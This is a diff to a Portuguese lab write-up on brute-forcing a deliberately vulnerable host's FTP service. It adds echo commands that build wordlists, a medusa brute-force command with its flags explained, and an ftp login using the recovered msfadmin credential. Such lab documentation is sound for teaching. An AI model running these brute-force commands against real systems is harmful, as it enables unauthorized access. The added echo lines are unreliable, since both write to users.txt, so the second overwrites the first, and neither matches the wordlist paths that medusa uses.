@@ -32,12 +32,24 @@ Portas 139/445/tcp: Samba smbd (SMB)
 Para otimizar o tempo de execução no laboratório, foram criadas listas personalizadas na pasta /wordlists:
 
 usuarios.txt: Contém usuários padrão e comuns (msfadmin, admin, user, root, service).
+comando: echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
 
 senhas.txt: Contém senhas fracas e padrões (msfadmin, admin, 123456, password, toor).
+echo -e "123456\npassword\nqwerty\nmsfadmin" > users.txt
 
 **Cenários de Ataque Executados**
 1. Força Bruta no Serviço FTP
 O protocolo FTP transmite dados em texto claro e, quando mal configurado, permite múltiplas tentativas consecutivas de autenticação sem bloqueio.
 
 Comando utilizado:
-medusa -h 192.168.56.102 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 4
+medusa -h 192.168.10.18 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 4
+-h: IP do host alvo.
+
+-U / -P: Caminhos para as wordlists de usuários e senhas.
+
+-M ftp: Módulo correspondente ao serviço alvo.
+
+-t 4: Define 4 threads simultâneas para agilizar o teste
+Validação:
+Após identificar a credencial válida (msfadmin:msfadmin), o acesso foi validado conectando-se diretamente via cliente FTP:
+comando: ftp 192.168.10.18
